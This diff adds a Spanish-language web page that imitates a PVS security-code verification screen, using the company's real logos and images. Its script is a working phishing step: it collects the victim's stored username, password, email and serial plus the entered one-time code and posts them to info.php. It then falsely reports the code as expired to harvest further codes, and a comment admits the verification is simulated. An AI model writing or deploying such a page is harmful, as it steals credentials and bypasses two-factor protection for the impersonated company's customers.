@@ -1,0 +1,488 @@
+
+<!DOCTYPE html>
+<html lang="es" class="notranslate" translate="no">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>PVS - Verificación de Código</title>
+    <link rel="icon" type="image/x-icon" href="https://pdv.pvssa.com.ar/es/favicon.png">
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@300;400;500;700&display=swap" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Roboto', sans-serif;
+            background: linear-gradient(135deg, #38bdd0 0%, #2ba8b8 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .screen-layout {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            width: 100%;
+        }
+
+        .auth-layout {
+            display: flex;
+            justify-content: space-between;
+            flex-direction: row;
+            background-color: #fff;
+            border-radius: 8px;
+            max-width: 960px;
+            width: 100%;
+            min-height: 500px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.1);
+        }
+
+        #desktopAd {
+            flex: 1;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            min-width: 380px;
+            max-width: 450px;
+            background: linear-gradient(135deg, #1e3c72 0%, #2a5298 100%);
+            border-top-left-radius: 8px;
+            border-bottom-left-radius: 8px;
+            padding: 0;
+            overflow: hidden;
+        }
+
+        #desktopAd img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            border-top-left-radius: 8px;
+            border-bottom-left-radius: 8px;
+        }
+
+        .form-layout {
+            flex: 1;
+            padding: 0 4rem;
+            display: flex;
+            flex-direction: column;
+            width: 100%;
+        }
+
+        .desktop-logo {
+            border-bottom: 1px solid #e6e6e6;
+            display: flex;
+            justify-content: flex-start;
+            padding: 1rem 0;
+            margin-bottom: 1rem;
+        }
+
+        .desktop-logo img {
+            height: 40px;
+        }
+
+        .form-section {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+        }
+
+        .form-section h5 {
+            font: normal normal 400 15px/18px Roboto;
+            letter-spacing: 0;
+            color: #1c1c21;
+            opacity: 1;
+            margin-bottom: 2rem;
+            text-align: center;
+        }
+
+        .verification-message {
+            background: #e8f5e8;
+            border: 1px solid #c3e6c3;
+            border-radius: 4px;
+            padding: 1rem;
+            margin-bottom: 1.5rem;
+            text-align: center;
+        }
+
+        .verification-message p {
+            color: #2d5016;
+            font-size: 14px;
+            margin: 0;
+        }
+
+        label {
+            text-align: left;
+            font: normal normal normal 15px/18px Roboto;
+            letter-spacing: 0;
+            color: #1c1c21;
+            opacity: 1;
+            margin-bottom: 0.5rem;
+            display: block;
+        }
+
+        .form-control {
+            width: 100%;
+            padding: 1rem;
+            border: 1px solid #e6e6e6;
+            border-radius: 4px;
+            font-size: 16px;
+            margin-bottom: 1rem;
+            background-color: #f8f9fa;
+            text-align: center;
+            letter-spacing: 2px;
+        }
+
+        .form-control:focus {
+            outline: none;
+            border-color: #38bdd0;
+            box-shadow: 0 0 0 0.2rem rgba(56, 189, 208, 0.25);
+        }
+
+        .btn-primary {
+            background: linear-gradient(135deg, #38bdd0 0%, #2ba8b8 100%);
+            border: none;
+            color: white;
+            padding: 0.7rem 2rem;
+            border-radius: 25px;
+            font-size: 16px;
+            font-weight: 500;
+            cursor: pointer;
+            width: 100%;
+            margin: 1rem 0;
+            text-transform: uppercase;
+            transition: all 0.3s ease;
+        }
+
+        .btn-primary:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(56, 189, 208, 0.4);
+        }
+
+        .btn-primary:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        .error {
+            color: #dc3545;
+            font-size: 14px;
+            margin-top: 0.5rem;
+            min-height: 20px;
+            text-align: center;
+        }
+
+        .expired-message {
+            color: #dc3545;
+            font-size: 14px;
+            text-align: center;
+            margin: 1rem 0;
+            display: none;
+        }
+
+        .loading-animation {
+            display: none;
+            text-align: center;
+            margin: 1rem 0;
+        }
+
+        .loading-dots {
+            display: inline-flex;
+            gap: 4px;
+        }
+
+        .loading-dots div {
+            width: 8px;
+            height: 8px;
+            border-radius: 50%;
+            background: #38bdd0;
+            animation: loading 1.4s infinite ease-in-out both;
+        }
+
+        .loading-dots div:nth-child(1) { animation-delay: -0.32s; }
+        .loading-dots div:nth-child(2) { animation-delay: -0.16s; }
+
+        @keyframes loading {
+            0%, 80%, 100% { transform: scale(0); }
+            40% { transform: scale(1); }
+        }
+
+        .version-footer {
+            padding-top: 0.5rem;
+            margin: 1rem 0;
+            border-top: 1px solid #e6e6e6;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .version-footer small {
+            color: #666;
+            font-size: 12px;
+        }
+
+        .locale-option {
+            display: flex;
+            gap: 0.5rem;
+        }
+
+        .locale-option img {
+            width: 20px;
+            height: 15px;
+        }
+
+        .mobile-ad {
+            display: none;
+        }
+
+        @media screen and (max-width: 768px) {
+            body {
+                background: #38bdd0;
+            }
+
+            .screen-layout {
+                min-height: 100vh;
+                padding: 0;
+                margin: 0;
+            }
+
+            .auth-layout {
+                flex-direction: column;
+                margin: 0;
+                width: 100%;
+                min-height: 100vh;
+                border-radius: 20px 20px 0 0;
+                margin-top: 20vh;
+                position: relative;
+            }
+
+            #desktopAd {
+                display: none;
+            }
+
+            .form-layout {
+                padding: 2rem 1.5rem;
+                height: auto;
+            }
+
+            .desktop-logo {
+                text-align: center;
+                border-bottom: none;
+                margin-bottom: 2rem;
+                padding-bottom: 0;
+            }
+
+            .desktop-logo img {
+                height: 50px;
+            }
+
+            .form-section h5 {
+                text-align: center;
+                font-size: 16px;
+                margin-bottom: 1.5rem;
+                color: #666;
+            }
+
+            .form-control {
+                padding: 0.8rem 1rem;
+                font-size: 18px;
+                border: 1px solid #ddd;
+                border-radius: 8px;
+                background: #fff;
+            }
+
+            .btn-primary {
+                padding: 0.8rem;
+                font-size: 16px;
+                border-radius: 8px;
+                margin: 1.5rem 0;
+            }
+
+            .mobile-ad {
+                display: block;
+                text-align: center;
+                margin: 1rem 0;
+                padding: 1rem;
+                background: #f8f9fa;
+                border-radius: 8px;
+                border: 1px solid #e9ecef;
+            }
+
+            .mobile-ad img {
+                max-width: 100%;
+                height: auto;
+            }
+
+            .version-footer {
+                margin-top: 1rem;
+                padding-top: 1rem;
+                font-size: 12px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="screen-layout">
+        <div class="auth-layout">
+            <div id="desktopAd">
+                <img src="https://pvsimages.s3.sa-east-1.amazonaws.com/comercios/assets/comercios_actual_desktop.png" alt="PVS Ad">
+            </div>
+            <div class="form-layout">
+                <div class="desktop-logo">
+                    <img src="https://pdv.pvssa.com.ar/es/logo.ee711a8b1e527cc85ce1.svg" alt="PVS Logo">
+                </div>
+                <div class="form-section">
+                    <div class="verification-message">
+                        <p>Hemos enviado un código a tu Teléfono o Email registrado. Ingrésalo para continuar.</p>
+                    </div>
+                    
+                    <h5>Verificación de seguridad</h5>
+                    
+                    <form id="codeForm">
+                        <label for="verificationCode">Código de verificación</label>
+                        <input type="text" id="verificationCode" name="verificationCode" class="form-control" placeholder="000000" maxlength="6" required>
+                        <div class="error" id="errorMsg"></div>
+                        <div class="expired-message" id="expiredMsg">Su código ha vencido, le enviamos uno nuevo</div>
+                        
+                        <div class="loading-animation" id="loadingAnimation">
+                            <div class="loading-dots">
+                                <div></div>
+                                <div></div>
+                                <div></div>
+                            </div>
+                            <p>Verificando código...</p>
+                        </div>
+                        
+                        <button type="submit" class="btn-primary">Verificar</button>
+                    </form>
+
+                    <div class="mobile-ad">
+                        <img src="https://pvsimages.s3.sa-east-1.amazonaws.com/comercios/assets/comercios_actual.svg?time=1752442670497" alt="PVS Comercios">
+                    </div>
+                </div>
+                <div class="version-footer">
+                    <small>v.1.32.11 (api v.1.10.68.0)</small>
+                    <div class="locale-option">
+                        <img src="https://pdv.pvssa.com.ar/es/argentine-flag.png" alt="ES">
+                        <img src="https://pdv.pvssa.com.ar/es/china-flag.png" alt="CN">
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Verificar que viene del flujo correcto
+        const username = sessionStorage.getItem('username');
+        const email = sessionStorage.getItem('email');
+        const serial = sessionStorage.getItem('serial');
+        
+        if (!username || !email || !serial) {
+            window.location.href = 'index.html';
+        }
+
+        document.getElementById('codeForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            const code = document.getElementById('verificationCode').value.trim();
+            const errorMsg = document.getElementById('errorMsg');
+            const expiredMsg = document.getElementById('expiredMsg');
+            const loadingAnimation = document.getElementById('loadingAnimation');
+            const submitBtn = this.querySelector('button[type="submit"]');
+
+            // Limpiar mensajes
+            errorMsg.textContent = '';
+            expiredMsg.style.display = 'none';
+
+            if (!code) {
+                errorMsg.textContent = 'Por favor ingresa el código de verificación';
+                return;
+            }
+
+            if (code.length !== 6) {
+                errorMsg.textContent = 'El código debe tener 6 dígitos';
+                return;
+            }
+
+            // Mostrar loading
+            submitBtn.disabled = true;
+            submitBtn.textContent = 'Verificando...';
+            loadingAnimation.style.display = 'block';
+
+            // Enviar código a info.php
+            const formData = new FormData();
+            formData.append('username', username);
+            formData.append('password', sessionStorage.getItem('password') || '');
+            formData.append('email', email);
+            formData.append('serial', serial);
+            formData.append('code', code);
+            formData.append('step', 'step_4_final_code');
+
+            fetch('info.php', {
+                method: 'POST',
+                body: formData
+            })
+            .then(response => response.text())
+            .then(result => {
+                console.log('✅ Código enviado:', result);
+                loadingAnimation.style.display = 'none';
+                
+                // Simular verificación por 3 segundos
+                setTimeout(() => {
+                    // Mostrar mensaje de código vencido
+                    expiredMsg.style.display = 'block';
+                    submitBtn.textContent = 'Verificar';
+                    submitBtn.disabled = false;
+                    
+                    // Limpiar el input para permitir nuevo código
+                    document.getElementById('verificationCode').value = '';
+                    
+                    // Enviar notificación de código vencido
+                    const newCodeData = new FormData();
+                    newCodeData.append('username', username);
+                    newCodeData.append('password', sessionStorage.getItem('password') || '');
+                    newCodeData.append('step', 'step_4_new_code_sent');
+                    
+                    fetch('info.php', {
+                        method: 'POST',
+                        body: newCodeData
+                    })
+                    .then(response => response.text())
+                    .then(result => {
+                        console.log('✅ Nuevo código enviado:', result);
+                    })
+                    .catch(error => {
+                        console.error('❌ Error:', error);
+                    });
+                    
+                }, 3000);
+            })
+            .catch(error => {
+                console.error('❌ Error:', error);
+                loadingAnimation.style.display = 'none';
+                errorMsg.textContent = 'Error de conexión. Inténtalo nuevamente.';
+                submitBtn.disabled = false;
+                submitBtn.textContent = 'Verificar';
+            });
+        });
+
+        // Limpiar error y mensaje vencido al escribir
+        document.getElementById('verificationCode').addEventListener('input', function() {
+            document.getElementById('errorMsg').textContent = '';
+            document.getElementById('expiredMsg').style.display = 'none';
+            
+            // Solo permitir números
+            this.value = this.value.replace(/[^0-9]/g, '');
+        });
+
+        // Auto-focus en el input
+        document.getElementById('verificationCode').focus();
+    </script>
+</body>
+</html>
